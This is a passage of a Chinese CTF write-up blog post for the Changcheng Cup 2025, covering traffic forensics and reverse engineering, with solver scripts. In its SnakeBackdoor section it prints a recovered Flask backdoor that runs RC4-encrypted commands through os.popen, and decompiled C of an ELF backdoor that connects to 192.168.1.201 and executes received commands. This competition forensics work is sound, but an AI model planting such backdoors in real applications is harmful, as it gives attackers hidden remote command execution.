>\xd0\xd8\\\r\xf1l\x84\x1a7\xcb\xde\x1e\xe6\x069\xeevn\xe7\xc6\xe6\x10\xc9\x91\xa4\xee\x9epc\x08O\x1e\xcclS\x06\r#\x14X\xeb\x03\x13\x1e\xd5\xe8`7\x9a\xef,\x98I\xe5\x19\xf8\x9c\xee\x9b\xb7\xfa\'\x1c\x1e\x05\x04\xf9W\xfcR\xf3\x99\xb6\x18\xac\xa4G\x1d\xca\x02\x94\x04\xa6"\x91l^\xc4r\xcb\xd2f\x16\xdf\xb7l\xe9\xe61"\xc1\xa4\xe9\x88\x93*\x84\x8d\x98\x85\xc5\x01\xc9Z\x1aKY\t\xe5\xa1\xc2\x18\xd73\xd2\x13\xa1\xca\x0cg9a\x17\xc9*\xa9\xce\xe1(\xcc\xd8Lb%\xca\xa06\x95]6\x97!\xce^\x94O\xc1+\xdd\x1e\xe8\xf0\x98V\x820\x84\xc4\xa3\x1b\xf8\xbc\x18\xf9c\x18\xd8\xc8\xe9\xf0\xe8h\xdf\x89\xb43\xb5\x1b\x18\xdbf$ql\xce\xe94\xb537\xec\xf6\x8c\x84\x19y\xa0\r.\x99\xe0o3\xbc\x1dU\xb3B\x95\x1a#\xaa~\x9f\xdf\xcbh\x03\xc7\xf0\xd7\xb6F\x1c1p\xa4\x90\x82\x8e\x03\x9d\x8d\rw\xd5(\xf3\x93\xab\xd2\xaa\x19qt\x030\x01\xae\x89\x93\xb17\xf7X\xad\x11\xb2\xa9ML\xb4\xaeuY;\x0fU-\xb4]\xcex;\xfa\xaf\x85D\xdcYf\xaa@OG\x05\x9cZ}\'\xe1!\xe7\xe1\x84\xce\x17\x0c\xc5k\x111\xc3\xd5\xf33\x9f\xd1\xbd\x94\xe0\xf6q(\xc3\r\x1f}\x88\xdf%\x13\xdfm\x05i\xe8\xa1\x0f\xd8\xfc\x81\xcb\x89\x1e\x1c\xe5'----------------------------------------    Length: 48----------------------------------------b'(\xb5/\xfd\x04\x009\x00\x00\x12\x05\n\x03tty\xdd\xe9o\x9d\xf5T\xcc\x8d\xc9\xe1\xe5\xda\xef,"x,\xad\x9a\xf7'----------------------------------------    Length: 59----------------------------------------b'(\xb5/\xfd\x04\x00\x91\x00\x00\x08\x01\x12\x0e\x08\x01\x12\nnot a tty\n\xa2|\xd10\x9e\x033.\xcd\x95\xc4kPD\r||kf*'----------------------------------------    Length: 58----------------------------------------b'(\xb5/\xfd\x04\x00\x89\x00\x00\x12\x0f\n\rpkill kworker\xc1C\xaf\x7f\xe2\x89\x12Y\x1b\xe6I<\xe5:\x17}\xcf>\xb2f'----------------------------------------
+```
+
+看到这里
+
+```
+----------------------------------------b'(\xb5/\xfd\x04\x00y\x00\x00\x12\r\n\x0bls /var/opt\xdd\xe3,Q{k\xe3\xf6\xe8tI`\xdf\x0b\x1f\xca\xc41\x96\x03'----------------------------------------    Length: 54----------------------------------------b"(\xb5/\xfd\x04\x00i\x00\x00\x08\x01\x12\t\x12\x07secret\n\xe7W\x0f\x02\x12\xba\x88\x8ef'x\x9eW5\xc2?w\xe2\x9b\x04"----------------------------------------    Length: 63----------------------------------------b'(\xb5/\xfd\x04\x00\xb1\x00\x00\x12\x14\n\x12base32 /var/opt/s*/\xf2\xa9\xf1\xbc#qD\xbcnz\x9e\xfa\n\x9b\xa6\xf5>\xea\xc8'----------------------------------------    Length: 120----------------------------------------b'(\xb5/\xfd\x04\x00y\x02\x00\x08\x01\x12K\x12IMZWGCZ33MI3WGNJYG4YDALJSMIYDCLJUMRSDILJYGUZDMLLBGRQTIN3BGY2WCMLBHF6QU===\n\xa1o\xf2\x12\xf2LB\x0bg2\xfb\xa3\xfdQq\xe3\xd6\xb5=\xe5'----------------------------------------
+```
+
+解码出
+
+```
+flag{b7c58700-2b01-4dd4-8526-a4a47a65a1a9}
+```
+
+## SnakeBackdoor
+
+图片都是wireshark或者cyberchef页面（
+
+### 第一关
+
+直接找最后一次login
+
+![image-20251228143612530](./images/02.webp)
+
+### 第二关
+
+，往下发现在打ssti
+
+找到
+
+![image-20251228143929645](./images/03.webp)
+
+### 第三关
+
+继续往下翻
+
+![image-20251228144313110](./images/04.webp)
+
+用cyberchef解
+
+![image-20251228144327844](./images/05.webp)
+
+倒序，base64，zlib
+
+![image-20251228145124504](./images/06.webp)
+
+多层
+
+![image-20251228145312529](./images/07.webp)
+
+最后
+
+```
+global exc_classglobal codeimport os,binasciiexc_class, code = app._get_exc_class_and_code(404)RC4_SECRET = b'v1p3r_5tr1k3_k3y'def rc4_crypt(data: bytes, key: bytes) -> bytes:  S = list(range(256))  j = 0  for i in range(256):    j = (j + S[i] + key[i % len(key)]) % 256    S[i], S[j] = S[j], S[i]  i = j = 0  res = bytearray()  for char in data:    i = (i + 1) % 256    j = (j + S[i]) % 256    S[i], S[j] = S[j], S[i]    res.append(char ^ S[(S[i] + S[j]) % 256])  return bytes(res)def backdoor_handler():  if request.headers.get('X-Token-Auth') != '3011aa21232beb7504432bfa90d32779':    return "Error"  enc_hex_cmd = request.form.get('data')  if not enc_hex_cmd:    return ""  try:    enc_cmd = binascii.unhexlify(enc_hex_cmd)    cmd = rc4_crypt(enc_cmd, RC4_SECRET).decode('utf-8', errors='ignore')    output_bytes = getattr(os, 'popen')(cmd).read().encode('utf-8', errors='ignore')    enc_output = rc4_crypt(output_bytes, RC4_SECRET)    return binascii.hexlify(enc_output).decode()  except:    return "Error"app.error_handler_spec[None][code][exc_class]=lambda error: backdoor_handler()
+```
+
+### 第四关
+
+攻击者上传了一个二进制后门，请写出木马进程执行的本体文件的名称，结果提交形式：flag{xxxxx}，仅写文件名不加路径
+
+弄出来压缩包带密码，看看前面发送什么
+
+![image-20251228150104993](./images/08.webp)
+
+密码弄到，交shell不对。。
+
+怀疑改名
+
+![image-20251228150754274](./images/09.webp)
+
+### 第五关
+
+分析elf代码
+
+```
+__int64 __fastcall main(int a1, char **a2, char **a3){  int v3; // eax  int v5; // [rsp+4h] [rbp-115Ch] BYREF  unsigned int v6; // [rsp+8h] [rbp-1158h] BYREF  unsigned int v7; // [rsp+Ch] [rbp-1154h] BYREF  _DWORD v8[4]; // [rsp+10h] [rbp-1150h] BYREF  _BYTE v9[128]; // [rsp+20h] [rbp-1140h] BYREF  _BYTE v10[128]; // [rsp+A0h] [rbp-10C0h] BYREF  char command[4096]; // [rsp+120h] [rbp-1040h] BYREF  struct sockaddr s; // [rsp+1120h] [rbp-40h] BYREF  int v13; // [rsp+1134h] [rbp-2Ch]  int v14; // [rsp+1138h] [rbp-28h]  int v15; // [rsp+113Ch] [rbp-24h]  FILE *stream; // [rsp+1140h] [rbp-20h]  int v17; // [rsp+1148h] [rbp-18h]  unsigned int seed; // [rsp+114Ch] [rbp-14h]  int fd; // [rsp+1150h] [rbp-10h]  int j; // [rsp+1154h] [rbp-Ch]  int v21; // [rsp+1158h] [rbp-8h]  int i; // [rsp+115Ch] [rbp-4h]
+  fd = socket(2, 1, 0);  if ( fd < 0 )    exit(1);  memset(&s, 48, sizeof(s));  s.sa_family = 2;  *(_DWORD *)&s.sa_data[2] = inet_addr("192.168.1.201");  *(_WORD *)s.sa_data = htons(0xE59Eu);  if ( connect(fd, &s, 0x10u) < 0 )  {    close(fd);    exit(1);  }  if ( (unsigned int)sub_18ED((unsigned int)fd, &v7, 4, 0) != 4 )  {    close(fd);    exit(1);  }  seed = (v7 >> 8) & 0xFF00 | (v7 << 8) & 0xFF0000 | (v7 << 24) | HIBYTE(v7);  srand(seed);  for ( i = 0; i <= 3; ++i )    v8[i] = rand();  sub_13B4(v10, v8, 0);  sub_13B4(v9, v8, 1);  while ( (unsigned int)sub_18ED((unsigned int)fd, &v6, 4, 0) == 4 )  {    v6 = (v6 >> 8) & 0xFF00 | (v6 << 8) & 0xFF0000 | (v6 << 24) | HIBYTE(v6);    if ( v6 <= 0x1000 && v6 && (v6 & 0xF) == 0 )    {      v21 = sub_18ED((unsigned int)fd, command, v6, 0);      if ( v21 != v6 )        break;      sub_1860(v10, 0, command, command, v21);      v17 = (unsigned __int8)command[v21 - 1];      if ( v17 && v17 <= 16 )        command[v21 - v17] = 0;      else        command[v21] = 0;      stream = popen(command, "r");      if ( stream )      {        v21 = fread(command, 1u, 0xFFFu, stream);        pclose(stream);        command[v21] = 0;      }      else      {        strcpy(command, "popen failed\n");        v21 = strlen(command);      }      v15 = v21;      v14 = 16 * (v21 / 16 + 1);      v13 = v14 - v21;      for ( j = v21; j < v14; command[j++] = v13 )        ;      sub_1860(v9, 1, command, command, v14);      v5 = (v14 >> 8) & 0xFF00 | (v14 << 8) & 0xFF0000 | (v14 << 24) | (v14 >> 24);      if ( (unsigned int)sub_197F((unsigned int)fd, &v5, 4, 0) != 4 )        break;      v3 = sub_197F((unsigned int)fd, command, v14, 0);      if ( v14 != v3 )        break;    }  }  close(fd);  return 0;}
+```
+
+随机数种子来自流量前4字节
+
+```
+if ( (unsigned int)sub_18ED((unsigned int)fd, &v7, 4, 0) != 4 )  {    close(fd);    exit(1);  }  seed = (v7 >> 8) & 0xFF00 | (v7 << 8) & 0xFF0000 | (v7 << 24) | HIBYTE(v7);  srand(seed);
+```
+
+分析找到
+
+![image-20251228152244055](./images/10.webp)
+
+根据代码逻辑生成key
+
+```
+import ctypesimport structimport binasciiSEED_INT = 882188358def get_key(seed):    libc = ctypes.CDLL("libc.so.6")    print(f"[*] 使用种子 (int): {seed}")    libc.srand(seed)    key_bytes = b""    for _ in range(4):        r = libc.rand()        key_bytes += struct.pack("<I", r)    key_hex = binascii.hexlify(key_bytes).decode()    print("-" * 30)    print(f"[+] 密钥 (Hex): {key_hex}")    print("-" * 30)
+if __name__ == "__main__":    get_key(SEED_INT)
+```
+
+```
+[*] 使用种子 (int): 882188358------------------------------[+] 密钥 (Hex): ac46fb610b313b4f32fc642d8834b456
+```
+
+补档一下vvvmmm，赛后复现的
+
+## vvvmmm
+
+upx脱壳
+
+没看到main从start开始看
+
+先运行
+
+```
+(base) ➜  ~ ./vvvmmm ___      ___  ___      ___  ___      ___  ___      ___  ___      ___  ___      ___|"  \    /"  ||"  \    /"  ||"  \    /"  ||"  \    /"  ||"  \    /"  ||"  \    /"  | \   \  //  /  \   \  //  /  \   \  //  /  \   \  //   | \   \  //   | \   \  //   |  \\  \/. ./    \\  \/. ./    \\  \/. ./   /\\  \/.    | /\\  \/.    | /\\  \/.    |   \.    //      \.    //      \.    //   |: \.        ||: \.        ||: \.        |    \\   /        \\   /        \\   /    |.  \    /:  ||.  \    /:  ||.  \    /:  |     \__/          \__/          \__/     |___|\__/|___||___|\__/|___||___|\__/|___|input %48c>aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaTry again~
+```
+
+搜字符串没搜到
+
+```
+// positive sp value has been detected, the output may be wrong!void __fastcall __noreturn start(__int64 a1, __int64 a2, int a3){  __int64 v3; // rax  int v4; // esi  __int64 v5; // [rsp-8h] [rbp-8h] BYREF  _UNKNOWN *retaddr; // [rsp+0h] [rbp+0h] BYREF
+  v4 = v5;  v5 = v3;  sub_51F450((unsigned int)sub_401C60, v4, (unsigned int)&retaddr, 0, 0, a3, (__int64)&v5);}
+```
+
+看sub_401C60感觉就不对劲
+
+```
+        sub_408330(*v72, 0, byte_64C3F0, 662);        sub_408850(*v72, 1879048192, 0x10000, 7);        *(_QWORD *)v55 = 1879113472;        sub_407DD0(*v72, 3, v55);        sub_408850(*v72, 0x10000000, 4096, 7);        sub_408850(*v72, 268439552, 4096, 7);        v19 = *v72;        v20 = j_ifunc_542170(v70);        sub_408330(v19, 0x10000000, v70, v20);        sub_408330(*v72, 268439552, &byte_64C6C0, 32);        *(_QWORD *)v56 = 0x10000000;        *(_QWORD *)v57 = 268439552;        sub_407DD0(*v72, 11, v56);        sub_407DD0(*v72, 12, v57);        sub_4099D0(*v72, 0, 662, 2000000, 0);
+```
+
+**断点**：下断点在 `sub_4099D0` 调用之前（此时解密已完成，但还没开始模拟）。
+
+**提取**：找到存放指令的内存地址（即代码中作为参数传递进去的指针），将那 **662 字节** 的内容 Dump 出来，保存为 `shellcode.bin`。
+
+662字节应该是byte_64C3F0的内容
+
+ida用RISC-V打开dump出来的bin文件
+
+c转代码
+
+倒是没有很长
+
+直接c，p，f5反编译开始是出错了
+
+问ai
+
+你的 blob **长度就是 0x296**，而“下一条顺序地址”就是 **0x296**。但 blob 到这里就没字节了。
+这在“JIT/VM 执行的 raw blob”里很常见：**用“跑出代码区 / 非法指令 trap”作为退出机制**，宿主（你这里很像 `sub_4099D0` 那个执行器）读寄存器 `a0` 作为返回值。
+
+所以 IDA 标 `noreturn` + Hex-Rays 给 `JUMPOUT(0x296)`，其实是合理的。
+
+如果你只是想让 IDA 反编译“好看”一点，可以在数据库里补两字节 `c.jr ra`（`82 80`）或补 4 字节 `ret`（`67 80 00 00`），但那是**为了分析**，不代表原始 blob 一定这么退出。
+
+所以直接在bin文件末尾补67 80 00 00了
+
+```
+bool __fastcall sub_0(__int64 a1, _BYTE *a2){  __int64 v2; // a2  unsigned __int8 *v3; // a1  unsigned __int64 v4; // a4  unsigned __int64 v5; // a2  __int64 *v6; // a1  _DWORD *v7; // a0  unsigned __int64 v8; // a2  unsigned __int64 v9; // a3  __int64 v10; // a4  __int64 v11; // a5  __int64 v12; // a4  __int64 v13; // a5  int v15; // [sp+4h] [-34h]  _DWORD v16[12]; // [sp+8h] [-30h] BYREF  __int64 vars0; // [sp+38h] [+0h] BYREF
+  v2 = (unsigned __int8)*a2;  if ( *a2 )  {    v3 = a2 + 1;    v4 = 1;    do    {      v4 = 32 * v4 - (v4 - v2);      v2 = *v3++;    }    while ( v2 );  }  else  {    v4 = 1;  }  v5 = v4 >> 16;  v6 = (__int64 *)v16;  v7 = (_DWORD *)(a1 + 4);  do  {    v16[11] = 324508639;    v8 = (unsigned int)v5 % 0x13579BDF;    v9 = (unsigned int)v4 % 0x13579BDF;    v10 = (unsigned int)v8 % 0x13579BDF;    v11 = (unsigned int)v9 % 0x13579BDF;    v8 <<= 32;    v12 = (((unsigned __int64)(v10 << 32) * (unsigned __int128)v8) >> 64) % 0x13579BDF;    v9 <<= 32;    v13 = (((unsigned __int64)(v11 << 32) * (unsigned __int128)v9) >> 64) % 0x13579BDF;    v8 >>= 32;    v9 >>= 32;    v5 = v12 * v8 % 0x13579BDF * v8 % 0x13579BDF * v8 % 0x13579BDF * v8 % 0x13579BDF * v8 % 0x13579BDF * v8 % 0x13579BDF       * v8       % 0x13579BDF       * v8       % 0x13579BDF       * v8       % 0x13579BDF       * v8       % 0x13579BDF       * v8       % 0x13579BDF;    v4 = v13 * v9 % 0x13579BDF * v9 % 0x13579BDF * v9 % 0x13579BDF * v9 % 0x13579BDF * v9 % 0x13579BDF * v9 % 0x13579BDF       * v9       % 0x13579BDF       * v9       % 0x13579BDF       * v9       % 0x13579BDF       * v9       % 0x13579BDF       * v9       % 0x13579BDF;    LODWORD(v13) = *v7 ^ v4;    *((_DWORD *)v6 - 1) = *(v7 - 1) ^ v5;    *(_DWORD *)v6++ = v13;    v7 += 2;  }  while ( v6 != &vars0 );  return (v16[0] == 0x534762D2)       + (v15 == 0x45034F63)       + (v16[2] == 0x44C3ED6A)       + (v16[1] == 0x44B36D04)       + (v16[5] == 0x3EDB7E6C)       + (v16[4] == 0x42A1E767)       + (v16[3] == 0x79BB60B0)       + (v16[7] == 0x4D3ABAA4)       + (v16[6] == 0x30E1551D)       + (v16[8] == 0x6AA29948)       + (v16[9] == 0x51CE8847)       + (v16[10] == 0x51623FAF) == 12;}
+```
+
+这个32位的应该是key
+
+```
+        sub_408330(*v72, 268439552, &byte_64C6C0, 32);
+```
+
+然后前面有异或修改
+
+动调拿就行
+
+知道key和最后密文，那这个算法肯定是可以逆向的了
+
+最终脚本
+
+```
+#!/usr/bin/env python3# -*- coding: utf-8 -*-
+import structimport sys
+MOD = 0x13579BDF
+# 目标常量（sub_0 里最终比较的 12 个 32-bit 值）W = [    0x45034F63,    0x534762D2,    0x44B36D04,    0x44C3ED6A,    0x79BB60B0,    0x42A1E767,    0x3EDB7E6C,    0x30E1551D,    0x4D3ABAA4,    0x6AA29948,    0x51CE8847,    0x51623FAF,]
+DEFAULT_KEY = b"e4Y8YRXVzg2HRrCUy35CM0Txq91HzMGZ"
+def u64(x: int) -> int:    return x & 0xFFFFFFFFFFFFFFFF
+def hash64_like_sub0(key: bytes) -> int:    """    对应 sub_0 开头：      v4=1      v4 = 31*v4 + b  (uint64 溢出)    """    h = 1    for b in key:        h = u64(31 * h + b)    return h
+def prng_round(seed_hi: int, seed_lo: int):    """    对应 sub_0 每轮更新：      x = (uint32)seed_lo % MOD      y = (uint32)seed_hi % MOD      seed_lo = x^13 mod MOD      seed_hi = y^13 mod MOD    其中 seed_hi 对应 v4，seed_lo 对应 v5    """    x = (seed_lo & 0xFFFFFFFF) % MOD    y = (seed_hi & 0xFFFFFFFF) % MOD    new_lo = pow(x, 13, MOD)    new_hi = pow(y, 13, MOD)    return new_hi, new_lo  # (v4, v5) 的新值
+def recover_input(key: bytes) -> bytes:    h = hash64_like_sub0(key)    v4 = h    v5 = h >> 16
+    in_words = []    for k in range(6):        v4, v5 = prng_round(v4, v5)           # 更新后 v5/v4 就是本轮 mask        mask_even = v5 & 0xFFFFFFFF          # 给偶数 word（in[2k]）        mask_odd  = v4 & 0xFFFFFFFF          # 给奇数 word（in[2k+1]）
+        in_even = (W[2*k]   ^ mask_even) & 0xFFFFFFFF        in_odd  = (W[2*k+1] ^ mask_odd ) & 0xFFFFFFFF
+        in_words.append(in_even)        in_words.append(in_odd)
+    payload = b"".join(struct.pack("<I", w) for w in in_words)    return payload
+def verify_like_sub0(key: bytes, payload: bytes) -> bool:    if len(payload) != 48:        return False    in_words = list(struct.unpack("<12I", payload))
+    h = hash64_like_sub0(key)    v4 = h    v5 = h >> 16
+    out = []    for k in range(6):        v4, v5 = prng_round(v4, v5)        mask_even = v5 & 0xFFFFFFFF        mask_odd  = v4 & 0xFFFFFFFF        out_even = (in_words[2*k]   ^ mask_even) & 0xFFFFFFFF        out_odd  = (in_words[2*k+1] ^ mask_odd ) & 0xFFFFFFFF        out.append(out_even)        out.append(out_odd)
+    return out == W
+def main():    key = DEFAULT_KEY    if len(sys.argv) >= 2:        key = sys.argv[1].encode()
+    payload = recover_input(key)
+    # 确认是否全 ASCII    try:        s = payload.decode("ascii")    except UnicodeDecodeError:        # 不应该发生；发生就打印 hex 方便你排查        print("[!] payload not ascii, hex =", payload.hex())        return
+    ok = verify_like_sub0(key, payload)    print("key   =", key.decode("ascii", errors="replace"))    print("input =", s)    print("verify=", ok)    print("flag{"+s+"}")
+if __name__ == "__main__":    main()
+```
+
+长城杯2025
+
+<https://mxym.github.io/posts/ccb2025/>
+
+作者
+
+mxym
+
+发布时间
+
+2025-12-31
+
+许可协议
+
+[CC BY-NC-SA 4.0](https://creativecommons.org/licenses/by-nc-sa/4.0/)
+
+[2025年总](/posts/2025year-summary/) [极客大挑战2025](/posts/geek2025/)
+
+© 2026 mxym. All Rights Reserved. /
+[RSS](/rss.xml) /
+[Sitemap](/sitemap-index.xml)
+Powered by
+[Astro](https://astro.build) &
+[DearNikki](https://github.com/Rabbit0w0/dear-nikki) (a [Fuwari](https://github.com/saicaca/fuwari) fork)
